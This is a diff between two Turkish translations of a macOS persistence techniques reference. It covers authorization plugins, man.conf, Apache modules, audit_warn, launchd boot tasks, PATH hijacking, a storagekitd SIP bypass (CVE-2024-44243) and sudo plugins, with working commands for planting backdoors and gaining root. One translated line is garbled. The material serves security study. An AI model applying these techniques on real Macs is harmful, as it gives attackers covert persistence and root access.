+Kalıcılığı sürdürmek için, kullanıcı oturum açtığında çalıştırılacak bir yetkilendirme eklentisi oluşturabilirsiniz. Bu eklentilerden birini nasıl oluşturacağınız hakkında daha fazla bilgi için önceki yazılara göz atın (ve dikkatli olun; kötü yazılmış bir eklenti erişiminizi kilitleyebilir ve Mac'inizi kurtarma modundan temizlemeniz gerekebilir).<sup>[[29]](#references)[[30]](#references)</sup>
 
 ```objectivec
 // Compile the code and create a real bundle
@@ -2141,13 +2141,13 @@ __attribute__((constructor)) static void run()
 }
 ```
 
-Bundle'ı yükleneceği konuma **taşıyın**:
+Yükleneceği konuma **taşıyın** :
 
 ```bash
 cp -r CustomAuth.bundle /Library/Security/SecurityAgentPlugins/
 ```
 
-Son olarak, bu Plugin'i yüklemek için **rule**'u ekleyin:
+Son olarak bu eklentiyi yüklemek için **kuralı** ekleyin:
 
 ```bash
 cat > /tmp/rule.plist <<EOF
@@ -2168,41 +2168,41 @@ EOF
 security authorizationdb write com.asdf.asdf < /tmp/rule.plist
 ```
 
-**`evaluate-mechanisms`**, yetkilendirme çerçevesine yetkilendirme için **harici bir mekanizmayı çağırması gerekeceğini** bildirir. Ayrıca **`privileged`**, mekanizmanın root olarak çalıştırılmasını sağlar.
+**`evaluate-mechanisms`** , yetkilendirme çerçevesine **yetkilendirme için harici bir mekanizmayı çağırması gerektiğini** bildirir. Ayrıca **`privileged`** , bunun root tarafından çalıştırılmasını sağlar.
 
-Bunu şu şekilde tetikleyin:
+Şununla tetikleyin:
 
 ```bash
 security authorize com.asdf.asdf
 ```
 
-Ve ardından **staff grubunun sudo** erişimi olmalıdır (doğrulamak için `/etc/sudoers` dosyasını okuyun).
+Ardından **staff grubunun sudo erişimi olmalıdır** (doğrulamak için `/etc/sudoers` dosyasını okuyun).
 
 ### Man.conf
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0030/](https://theevilbit.github.io/beyond/beyond_0030/)<sup>[[31]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0030/](https://theevilbit.github.io/beyond/beyond_0030/)<sup>[[31]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
-  - Ancak root olmanız ve kullanıcının man kullanması gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Sandbox'ı atlamak için kullanışlıdır: [🟠](https://emojipedia.org/large-orange-circle)
+  - Ancak root olmanız ve kullanıcının man komutunu kullanması gerekir
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-34"></span>Konum
 
 - **`/private/etc/man.conf`**
-  - Root gerekir
+  - Root yetkisi gerekir
   - **`/private/etc/man.conf`**: man her kullanıldığında
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-3"></span>Açıklama ve İstismar
 
-**`/private/etc/man.conf`** yapılandırma dosyası, man dokümantasyon dosyaları açılırken kullanılacak binary/script'i belirtir. Dolayısıyla çalıştırılabilir dosyanın yolu değiştirilerek kullanıcı bazı belgeleri okumak için man'ı her kullandığında bir backdoor çalıştırılabilir.<sup>[[31]](#references)</sup>
+**`/private/etc/man.conf`** yapılandırma dosyası, man belgelendirme dosyaları açılırken kullanılacak ikili dosyayı/komut dosyasını belirtir. Bu nedenle çalıştırılabilir dosyanın yolu değiştirilerek, kullanıcı belgeleri okumak için man komutunu her kullandığında bir arka kapı çalıştırılabilir.<sup>[[31]](#references)</sup>
 
-Örneğin, **`/private/etc/man.conf`** dosyasında şunu ayarlayın:
+Örneğin, **`/private/etc/man.conf`** dosyasına şunu ekleyin:
 
 ```
 MANPAGER /tmp/view
 ```
 
-Ardından `/tmp/view`'ı şu şekilde oluşturun:
+Ardından `/tmp/view` dosyasını şu şekilde oluşturun:
 
 ```bash
 #!/bin/zsh
@@ -2214,30 +2214,30 @@ touch /tmp/manconf
 
 ### Apache2
 
-**Writeup**: [https://theevilbit.github.io/beyond/beyond_0025/](https://theevilbit.github.io/beyond/beyond_0025/)<sup>[[32]](#references)</sup>
+**Yazı**: [https://theevilbit.github.io/beyond/beyond_0025/](https://theevilbit.github.io/beyond/beyond_0025/)<sup>[[32]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
+- Sandbox'ı atlamak için kullanışlıdır: [🟠](https://emojipedia.org/large-orange-circle)
   - Ancak root olmanız ve apache'nin çalışıyor olması gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
-  - Httpd'nin entitlement'ları yok
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
+  - Httpd'nin yetkilendirmeleri yok
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-35"></span>Konum
 
 - **`/etc/apache2/httpd.conf`**
   - Root gerekir
   - Tetikleyici: Apache2 başlatıldığında
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-4"></span>Açıklama ve Exploit
 
-`/etc/apache2/httpd.conf` dosyasında aşağıdaki gibi bir satır ekleyerek bir modülün yüklenmesini belirtebilirsiniz:<sup>[[32]](#references)</sup>
+`/etc/apache2/httpd.conf` dosyasında, aşağıdaki gibi bir satır ekleyerek bir modülün yüklenmesini belirtebilirsiniz:<sup>[[32]](#references)</sup>
 
 ```bash
 LoadModule my_custom_module /Users/Shared/example.dylib "My Signature Authority"
 ```
 
-Bu şekilde derlenmiş modülünüz Apache tarafından yüklenir. Tek yapmanız gereken, ya **geçerli bir Apple sertifikasıyla imzalamak** ya da sisteme **yeni bir güvenilir sertifika ekleyip** modülü onunla **imzalamak**.
+Bu şekilde, derlediğiniz modül Apache tarafından yüklenir. Tek yapmanız gereken ya **geçerli bir Apple sertifikasıyla imzalamak** ya da sisteme **yeni bir güvenilir sertifika ekleyip** bu sertifikayla **imzalamaktır** .
 
-Ardından, gerekirse sunucunun başlatıldığından emin olmak için şunu çalıştırabilirsiniz:
+Ardından, gerekirse sunucunun başlatılacağından emin olmak için şunu çalıştırabilirsiniz:
 
 ```bash
 sudo launchctl load -w /System/Library/LaunchDaemons/org.apache.httpd.plist
@@ -2257,40 +2257,40 @@ static void myconstructor(int argc, const char **argv)
 }
 ```
 
-### BSM audit framework
+### <span class="translation-source-anchor" id="bsm-audit-framework"></span>BSM denetim çerçevesi
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0031/](https://theevilbit.github.io/beyond/beyond_0031/)<sup>[[33]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0031/](https://theevilbit.github.io/beyond/beyond_0031/)<sup>[[33]](#references)</sup>
 
 - Sandbox'ı atlatmak için kullanışlı: [🟠](https://emojipedia.org/large-orange-circle)
   - Ancak root olmanız, auditd'nin çalışıyor olması ve bir uyarıya neden olmanız gerekir
-- TCC bypass: [🔴](https://emojipedia.org/large-red-circle)
+- TCC atlatma: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-36"></span>Konum
 
 - **`/etc/security/audit_warn`**
   - Root gerekir
   - **Tetikleyici**: auditd bir uyarı algıladığında
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-5"></span>Açıklama ve Exploit
 
-auditd bir uyarı algıladığında **`/etc/security/audit_warn`** betiği **çalıştırılır**. Bu nedenle payload'unuzu bu betiğe ekleyebilirsiniz.<sup>[[33]](#references)</sup>
+auditd bir uyarı algıladığında **`/etc/security/audit_warn`** betiği **çalıştırılır**. Bu nedenle yük kodunuzu buraya ekleyebilirsiniz.<sup>[[33]](#references)</sup>
 
 ```bash
 echo "touch /tmp/auditd_warn" >> /etc/security/audit_warn
 ```
 
-`sudo audit -n` ile bir uyarıyı zorla tetikleyebilirsiniz.
+`sudo audit -n` ile bir uyarıyı zorla oluşturabilirsiniz.
 
-### Başlangıç Öğeleri
+### <span class="translation-source-anchor" id="startup-items"></span>Başlangıç Öğeleri
 
-> [!CAUTION] > **Bu özellik kullanımdan kaldırılmıştır; bu nedenle bu dizinlerde hiçbir şey bulunmamalıdır.**
+> [!CAUTION] > **Bu kullanımdan kaldırılmıştır; dolayısıyla bu dizinlerde hiçbir şey bulunmamalıdır.**
 
-**StartupItem**, `/Library/StartupItems/` veya `/System/Library/StartupItems/` dizinlerinden birinde bulunması gereken bir dizindir. Bu dizin oluşturulduktan sonra iki belirli dosyayı içermelidir:
+**StartupItem** , `/Library/StartupItems/` veya `/System/Library/StartupItems/` dizinlerinden birinin içinde bulunması gereken bir dizindir. Bu dizin oluşturulduğunda, iki belirli dosyayı içermelidir:
 
-1. Bir **rc script**: Başlangıçta çalıştırılan bir shell script.
-2. Özellikle `StartupParameters.plist` adını taşıyan ve çeşitli yapılandırma ayarlarını içeren bir **plist file**.
+1. Bir **rc betiği**: Başlangıçta çalıştırılan bir kabuk betiği.
+2. Belirli olarak `StartupParameters.plist` adı verilen ve çeşitli yapılandırma ayarlarını içeren bir **plist dosyası**.
 
-Başlangıç sürecinin bu dosyaları tanıyıp kullanabilmesi için hem rc script'in hem de `StartupParameters.plist` dosyasının **StartupItem** dizini içinde doğru konumlandırıldığından emin olun.
+Başlangıç işleminin bu dosyaları tanıyıp kullanabilmesi için hem rc betiğinin hem de `StartupParameters.plist` dosyasının **StartupItem** dizinine doğru şekilde yerleştirildiğinden emin olun.
 
 {{#tabs}}
 {{#tab name="StartupParameters.plist"}}
@@ -2341,13 +2341,13 @@ RunService "$1"
 ### ~~emond~~
 
 > [!CAUTION]
-> Bu bileşeni macOS sistemimde bulamadım; daha fazla bilgi için writeup'a bakın.
+> Bu bileşeni macOS'umda bulamıyorum; daha fazla bilgi için yazıya göz atın
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0023/](https://theevilbit.github.io/beyond/beyond_0023/)<sup>[[34]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0023/](https://theevilbit.github.io/beyond/beyond_0023/)<sup>[[34]](#references)</sup>
 
-Apple tarafından kullanıma sunulan **emond**, yeterince geliştirilmemiş veya terk edilmiş olabilecek bir günlükleme mekanizmasıdır; ancak hâlâ erişilebilir durumdadır. Bir Mac yöneticisi için özellikle yararlı olmasa da bu belirsiz servis, çoğu macOS yöneticisinin fark etmeyeceği, tehdit aktörleri için ince bir persistence yöntemi olarak kullanılabilir.<sup>[[34]](#references)</sup>
+Apple tarafından sunulan **emond** , yeterince geliştirilmemiş ya da terk edilmiş gibi görünen bir günlük kaydı mekanizmasıdır; ancak hâlâ erişilebilir durumdadır. Bir Mac yöneticisine pek faydası olmasa da bu görece bilinmeyen hizmet, tehdit aktörleri için çoğu macOS yöneticisinin fark etmeyeceği gizli bir kalıcılık yöntemi olabilir.<sup>[[34]](#references)</sup>
 
-Varlığından haberdar olanlar için **emond**'un kötü amaçlı kullanımını tespit etmek kolaydır. Sistemin bu servise ait LaunchDaemon'u, çalıştırılacak script'leri tek bir dizinde arar. Bunu incelemek için şu komut kullanılabilir:
+Varlığından haberdar olanlar için **emond** 'un kötü amaçlı kullanımlarını tespit etmek kolaydır. Bu hizmetin sistem LaunchDaemon'u, çalıştırılacak betikleri tek bir dizinde arar. Bunu incelemek için şu komut kullanılabilir:
 
 ```bash
 ls -l /private/var/db/emondClients
@@ -2355,33 +2355,33 @@ ls -l /private/var/db/emondClients
 
 ### ~~XQuartz~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0018/](https://theevilbit.github.io/beyond/beyond_0018/)<sup>[[3]](#references)</sup>
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-37"></span>Konum
 
 - **`/opt/X11/etc/X11/xinit/privileged_startx.d`**
   - Root yetkisi gerekir
   - **Tetikleyici**: XQuartz ile
 
-#### Açıklama ve Exploit
+#### <span class="translation-source-anchor" id="description--exploit-6"></span>Açıklama ve İstismar
 
-XQuartz **artık macOS'ta yüklü değildir**; daha fazla bilgi için writeup'a bakın.<sup>[[3]](#references)</sup>
+XQuartz artık **macOS'ta yüklü değildir**; daha fazla bilgi için yazıya göz atın.<sup>[[3]](#references)</sup>
 
-### ~~kext~~
+### <span class="translation-source-anchor" id="kext"></span>~~çekirdek uzantısı~~
 
 > [!CAUTION]
-> Bir kext'i yüklemek root yetkisiyle bile o kadar karmaşıktır ki, elinizde bir exploit yoksa bu, pratik bir sandbox-escape veya persistence tekniği olarak değerlendirilmez.
+> Root yetkisine sahip olsanız bile bir kext yüklemek o kadar karmaşıktır ki, bir istismarınız yoksa bu yöntem pratik bir korumalı alanı aşma veya kalıcılık tekniği sayılmaz.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-38"></span>Konum
 
-Bir KEXT'i başlangıç öğesi olarak yüklemek için **aşağıdaki konumlardan birine yüklenmesi gerekir**:
+Bir KEXT'i başlangıç öğesi olarak yüklemek için **aşağıdaki konumlardan birine yüklenmesi** gerekir:
 
 - `/System/Library/Extensions`
-  - OS X işletim sisteminde yerleşik olarak bulunan KEXT dosyaları.
+  - OS X işletim sistemine yerleşik KEXT dosyaları.
 - `/Library/Extensions`
-  - 3. taraf yazılımlar tarafından yüklenen KEXT dosyaları
+  - Üçüncü taraf yazılımlar tarafından yüklenen KEXT dosyaları
 
-Şu anda yüklü olan kext dosyalarını şu komutla listeleyebilirsiniz:
+Şu komutla şu anda yüklü olan kext dosyalarını listeleyebilirsiniz:
 
 ```bash
 kextstat #List loaded kext
@@ -2391,42 +2391,42 @@ kextunload /path/to/kext.kext
 kextunload -b com.apple.driver.ExampleBundle
 ```
 
-Daha fazla bilgi için [**kernel extensions konusundaki bu bölüme bakın**](macos-security-and-privilege-escalation/mac-os-architecture/index.html#i-o-kit-drivers).
+Daha fazla bilgi için [**kernel uzantıları hakkındaki bu bölüme bakın**](macos-security-and-privilege-escalation/mac-os-architecture/index.html#i-o-kit-drivers).
 
 ### ~~amstoold~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0029/](https://theevilbit.github.io/beyond/beyond_0029/)<sup>[[35]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0029/](https://theevilbit.github.io/beyond/beyond_0029/)<sup>[[35]](#references)</sup>
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-39"></span>Konum
 
 - **`/usr/local/bin/amstoold`**
-  - Root yetkisi gerekir
+  - Root erişimi gerekli
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-26"></span>Açıklama ve istismar
 
-Görünüşe göre `/System/Library/LaunchAgents/com.apple.amstoold.plist` içindeki `plist`, bir XPC service sunarken bu binary'yi kullanıyordu... Sorun şu ki binary mevcut değildi; dolayısıyla buraya bir şey yerleştirebilir ve XPC service çağrıldığında binary'nizin çalışmasını sağlayabilirdiniz.<sup>[[35]](#references)</sup>
+Görünüşe göre `plist`, `/System/Library/LaunchAgents/com.apple.amstoold.plist` içinden bu ikiliyi kullanırken bir XPC hizmetini dışa sunuyordu... Sorun şu ki ikili dosya mevcut değildi; bu nedenle oraya bir şey yerleştirebilirdiniz ve XPC hizmeti çağrıldığında ikili dosyanız çalıştırılırdı.<sup>[[35]](#references)</sup>
 
-Bunu artık macOS'umda bulamıyorum.
+Artık bunu macOS'umda bulamıyorum.
 
 ### ~~xsanctl~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0015/](https://theevilbit.github.io/beyond/beyond_0015/)<sup>[[36]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0015/](https://theevilbit.github.io/beyond/beyond_0015/)<sup>[[36]](#references)</sup>
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-40"></span>Konum
 
 - **`/Library/Preferences/Xsan/.xsanrc`**
-  - Root yetkisi gerekir
-  - **Tetikleyici**: Service çalıştırıldığında (nadiren)
+  - Root erişimi gerekli
+  - **Tetikleyici**: Hizmet çalıştırıldığında (nadiren)
 
-#### Açıklama ve exploit
+#### <span class="translation-source-anchor" id="description--exploit-7"></span>Açıklama ve istismar
 
-Görünüşe göre bu script'i çalıştırmak pek yaygın değil ve macOS'umda bile bulamadım. Daha fazla bilgi için writeup'a bakın.<sup>[[36]](#references)</sup>
+Görünüşe göre bu betiği çalıştırmak pek yaygın değil; macOS'umda bile bulamadım. Daha fazla bilgi istiyorsanız yazıya bakın.<sup>[[36]](#references)</sup>
 
 ### ~~/etc/rc.common~~
 
-> [!CAUTION] > **Bu, modern MacOS sürümlerinde çalışmıyor**
+> [!CAUTION] > **Bu, modern macOS sürümlerinde çalışmıyor**
 
-Başlangıçta çalıştırılacak **komutları buraya yerleştirmek** de mümkündür. Normal bir rc.common betiği örneği:
+Buraya **başlangıçta çalıştırılacak komutlar** da yerleştirilebilir. Normal bir rc.common betiği örneği:
 
 ```bash
 #
@@ -2521,49 +2521,49 @@ RunService ()
 }
 ```
 
-### launchd Boot Görevleri
+### <span class="translation-source-anchor" id="launchd-boot-tasks"></span>launchd Önyükleme Görevleri
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0034/](https://theevilbit.github.io/beyond/beyond_0034/)<sup>[[40]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0034/](https://theevilbit.github.io/beyond/beyond_0034/)<sup>[[40]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (root gerekir)
-- Root gerekir; ayrıca kullanılan yola bağlı olarak **SIP bypass** veya **`kTCCServiceSystemPolicySysAdminFiles`**/Full Disk Access izni gerekir
+- Korumalı alanı atlatmak için yararlı: [🔴](https://emojipedia.org/large-red-circle) (root erişimi gerekir)
+- Root erişimi ve ayrıca yola bağlı olarak bir **SIP atlatması** ya da **`kTCCServiceSystemPolicySysAdminFiles`**/Tam Disk Erişimi izni gerekir
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-41"></span>Konum
 
-`launchd`, erken aşamadaki "boot görevlerini" tanımlayan bir plist'i **`__TEXT,__config`** bölümünde barındırır. Varsayılan olarak bulunmayan ve bir saldırgan tarafından oluşturulabilecek çeşitli referans betikleri/ikili dosyalar:
+`launchd`, erken dönem "önyükleme görevlerini" açıklayan bir plist'i **`__TEXT,__config`** bölümüne gömer. Varsayılan olarak mevcut **olmayan** ve saldırgan tarafından oluşturulabilecek çeşitli başvuru betikleri/ikili dosyaları:
 
-- SIP-bypass kümesi: **`/Library/Apple/usr/libexec/finish_demo_restore`**, **`/private/var/install/shutdown_installer_tasks`**, **`/private/var/install/deferred_install`**
-- TCC/FDA kümesi: **`/etc/rc.server`**, **`/etc/rc.cdrom`**, **`/etc/rc.netboot`** (`rc.netboot` yalnızca Sequoia+ sürümlerinde önceden bulunur)
+- SIP atlatma kümesi: **`/Library/Apple/usr/libexec/finish_demo_restore`**, **`/private/var/install/shutdown_installer_tasks`**, **`/private/var/install/deferred_install`**
+- TCC/FDA kümesi: **`/etc/rc.server`**, **`/etc/rc.cdrom`**, **`/etc/rc.netboot`** (`rc.netboot` yalnızca Sequoia ve sonraki sürümlerde önceden bulunur)
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-27"></span>Açıklama ve İstismar
 
-`launchd`'nin çalıştıracağı dosyaları ve desteklenen anahtarları (`Program`, `ProgramArguments`, `PerformAfterUserspaceReboot`, `RequireSuccess`…) görmek için gömülü görev tablosunu dökün:
+Hangi dosyaları `launchd`'nin çalıştıracağını ve desteklenen anahtarları (`Program`, `ProgramArguments`, `PerformAfterUserspaceReboot`, `RequireSuccess`…) görmek için gömülü görev tablosunu dökümleyin:
 
 ```bash
 otool -X -s __TEXT __config /sbin/launchd | awk '{print $2 $3 $4 $5}' | \
   xxd -r -p | hexdump -v -e '1/4 "%08x"' -e '"\n"' | xxd -r -p
 ```
 
-Referans verilen dosyalardan birini (ör. `/etc/rc.server`) oluşturmak, `launchd`'ın bir sonraki (userspace) reboot sırasında dosyayı çalıştırmasını sağlar. En kullanışlı girdiler SIP tarafından engellenir veya TCC SysAdminFiles/Full Disk Access gerektirir; bu nedenle bu, root seviyesinde, reboot ile tetiklenen bir tekniktir.<sup>[[40]](#references)</sup>
+Başvurulan dosyalardan birini (ör. `/etc/rc.server`) oluşturmak, `launchd`'nin bir sonraki (kullanıcı alanı) yeniden başlatmada bu dosyayı çalıştırmasını sağlar. En kullanışlı girdiler SIP tarafından engellenir veya TCC SysAdminFiles/Tam Disk Erişimi gerektirir; bu nedenle bu, root düzeyinde ve yeniden başlatmayla tetiklenen bir tekniktir.<sup>[[40]](#references)</sup>
 
 ### ~~NVRAM (`apple-trusted-trampoline`)~~
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0035/](https://theevilbit.github.io/beyond/beyond_0035/)<sup>[[41]](#references)</sup>
+Yazı: [https://theevilbit.github.io/beyond/beyond_0035/](https://theevilbit.github.io/beyond/beyond_0035/)<sup>[[41]](#references)</sup>
 
-`rc.trampoline` boot görevi, boot sırasında `apple-trusted-trampoline` NVRAM değişkeninde saklanan **platform (Apple-imzalı) bir binary** çalıştırır; ancak **yalnızca `rc.trampoline=1` boot-arg ayarlanmışsa ve SIP devre dışıysa** (yaklaşık 390&nbsp;KB boyut sınırı ve blocking/return-fast kısıtlamasıyla). **root + SIP devre dışı + Apple-imzalı payload** gerektirdiğinden, gerçek dünyada persistence için pratik değildir ve burada yalnızca eksiksiz olması için listelenmiştir.<sup>[[41]](#references)</sup>
+`rc.trampoline` önyükleme görevi, önyükleme sırasında `apple-trusted-trampoline` NVRAM değişkeninde depolanan **platform (Apple imzalı) bir ikili dosyayı** çalıştırır, ancak **yalnızca `rc.trampoline=1` önyükleme argümanı ayarlanmışsa ve SIP devre dışıysa** (yaklaşık 390&nbsp;KB boyut sınırı ve işlemin engelleme yapması/hızlı dönmesi şartıyla). **root + SIP'in devre dışı olması + Apple imzalı bir yük** gerektirdiğinden, gerçek dünyada kalıcılık sağlamak için pratikte kullanışsızdır ve burada yalnızca eksiksiz olması için listelenmiştir.<sup>[[41]](#references)</sup>
 
-### /etc/paths ve /etc/paths.d (PATH hijack)
+### <span class="translation-source-anchor" id="etcpaths-and-etcpathsd-path-hijack"></span>/etc/paths ve /etc/paths.d (PATH ele geçirme)
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (yazmak için root gerekir)
+- Sandbox'ı atlatmak için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (yazmak için root gerekir)
 - Root gerekir
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-42"></span>Konum
 
-- **`/etc/paths`** ve **`/etc/paths.d/*`** — oturum açıldığında varsayılan `PATH`'i oluşturmak için **`path_helper`** tarafından (`/etc/zprofile` içinden çağrılır) okunur.
+- **`/etc/paths`** ve **`/etc/paths.d/*`** — **`path_helper`** tarafından okunur (<c1>...’den çağrılır `/etc/zprofile` dosyasından çağrılır) oturum açıldığında varsayılan `PATH`'i oluşturmak için.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-28"></span>Açıklama ve İstismar
 
-Her ikisinin de sahibi root'tur. Saldırganın kontrolündeki bir dizini öne eklemek (`/etc/paths` dosyasını düzenleyerek veya `/etc/paths.d/` içine bir dosya bırakarak), bu dizinin her yeni login shell'in `PATH`'inde üst sıralarda yer almasını sağlar. Böylece yaygın bir komutun (`ls`, `git`, …) adını taşıyan kötü amaçlı bir binary, gerçek komutu **gölgeleyecek** ve kurban onu bir sonraki çalıştırışında devreye girecektir.
+Her ikisinin de sahibi root'tur. Saldırganın denetimindeki bir dizini öne eklemek (`/etc/paths` dosyasını düzenleyerek veya `/etc/paths.d/` içine bir dosya bırakarak), bu dizinin yeni açılan her oturum kabuğunun `PATH` değerinde üst sıralarda görünmesini sağlar; böylece yaygın bir komut (`ls`, `git`, …) gibi adlandırılmış kötü amaçlı bir ikili dosya, asıl dosyanın **önüne geçer** ve kurban komutu bir sonraki çalıştırışında devreye girer.
 
 ```bash
 # e.g. Homebrew already ships a /etc/paths.d entry; an attacker drops their own
@@ -2571,35 +2571,35 @@ echo "/private/tmp/evil" | sudo tee /etc/paths.d/00-evil
 # -> /private/tmp/evil is prepended to PATH for new login shells
 ```
 
-### storagekitd SIP Bypass (CVE-2024-44243)
+### <span class="translation-source-anchor" id="storagekitd-sip-bypass-cve-2024-44243"></span>storagekitd SIP Atlatması (CVE-2024-44243)
 
-Writeup: [https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)<sup>[[46]](#references)</sup>
+Yazı: [https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)<sup>[[46]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (root gerekir)
-- Root gerekir; sonuç **SIP'yi bypass eder**. macOS **15.0–15.1** etkilenir, **15.2** sürümünde düzeltildi.
+- Sandbox'ı atlatmak için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (root gerekir)
+- Root gerekir; sonuç **SIP'i atlatır**. Etkilenen macOS sürümleri: **15.0–15.1**; **15.2** sürümünde düzeltildi.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-43"></span>Konum
 
-- **`/Library/Filesystems/`** dizinine bir filesystem bundle bırakın.
+- Bir dosya sistemi paketini **`/Library/Filesystems/`** konumuna bırakın.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-29"></span>Açıklama ve İstismar
 
-`storagekitd`, **`com.apple.rootless.install.heritable`** entitlement'ına sahiptir ve filesystem bundle'ların binary'lerini, bu SIP bypass yeteneği **devralınmış** şekilde başlatır. Saldırgan, kötü amaçlı bir filesystem bundle yerleştirerek SIP bypass ile kod çalıştırabilir; böylece **kalıcı kernel extensions** yükleyebilir veya SIP korumalı `LaunchDaemon` dizinlerine yazabilir. Bu kalıcılık normal korumalara karşı koyar ve onlardan etkilenmeden sürer.<sup>[[46]](#references)</sup> Apple, bu sorunu macOS Sequoia 15.2'de düzeltti.
+`storagekitd`, **`com.apple.rootless.install.heritable`** yetkisine sahiptir ve bu SIP atlatma özelliğini **devralmış** dosya sistemi paketlerinin ikili dosyalarını başlatmıştır. Kötü amaçlı bir dosya sistemi paketi yerleştirerek saldırgan, SIP'yi atlatan kod çalıştırıp **kalıcı çekirdek uzantıları** yükleyebilir veya SIP tarafından korunan `LaunchDaemon` dizinlerine yazabilir — normal korumaları aşarak onlardan sağ çıkabilen kalıcılık.<sup>[[46]](#references)</sup> Apple bu sorunu macOS Sequoia 15.2'de düzeltti.
 
-### sudo eklentileri (/etc/sudo.conf)
+### <span class="translation-source-anchor" id="sudo-plugins-etcsudoconf"></span>sudo eklentileri (/etc/sudo.conf)
 
-Writeup: [On Writing Sudo Plugins (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)<sup>[[51]](#references)</sup>
+Yazı: [Sudo Eklentileri Yazma (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)<sup>[[51]](#references)</sup>
 
-- Sandbox'ı bypass etmek için kullanışlı: [🔴](https://emojipedia.org/large-red-circle) (`/etc/sudo.conf` dosyasına yazmak için root gerekir)
-- Yüklemek için root gerekir; eklenti daha sonra **her `sudo` çağrısında** çalışır (setuid-root bağlamında)
+- Korumalı alanı atlatmak için kullanışlıdır: [🔴](https://emojipedia.org/large-red-circle) (`/etc/sudo.conf` dosyasına yazmak için root gerekir)
+- Kurulum için root gerekir; eklenti daha sonra **her `sudo` çağrısında** çalışır (setuid-root bağlamında)
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-44"></span>Konum
 
-- **`/etc/sudo.conf`** — `Plugin` satırları, **`/usr/libexec/sudo/`** dizinindeki (veya mutlak bir yoldaki) shared object'leri yükler. Varsayılan olarak bulunmaz (sudo yerleşik bir policy kullanır), bu nedenle oluşturulması temiz bir hook sağlar.
+- **`/etc/sudo.conf`** — `Plugin` satırları, paylaşılan nesneleri **`/usr/libexec/sudo/`** konumundan (veya mutlak bir yoldan) yükler. Varsayılan olarak bulunmaz (sudo yerleşik bir ilke kullanır), bu nedenle oluşturulması temiz bir kanca sağlar.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-30"></span>Açıklama ve İstismar
 
-`sudo`, policy/approval/audit eklentilerini `/etc/sudo.conf` dosyasından yükler. `sudo` setuid-root olduğundan, kötü amaçlı bir shared-object eklentisi **herhangi bir kullanıcı `sudo` çalıştırdığında root yetkileriyle** çalışır. Bu, her sudo komutunu da görebilen kalıcı root erişimi sağlar.<sup>[[51]](#references)</sup> macOS, plugin API'sini destekleyen sudo 1.9.x sürümünü içerir.
+`sudo`, ilke/onay/denetim eklentilerini `/etc/sudo.conf` dosyasından yükler. `sudo` setuid-root olduğundan, kötü amaçlı bir paylaşılan nesne eklentisi **herhangi bir kullanıcı `sudo` komutunu her çalıştırdığında root ayrıcalıklarıyla** yürütülür — her sudo komutunu da görebilen kalıcı root erişimi sağlar.<sup>[[51]](#references)</sup> macOS, eklenti API'sini destekleyen sudo 1.9.x sürümünü içerir.
 
 ```bash
 # As root: load a malicious audit/approval plugin on every sudo
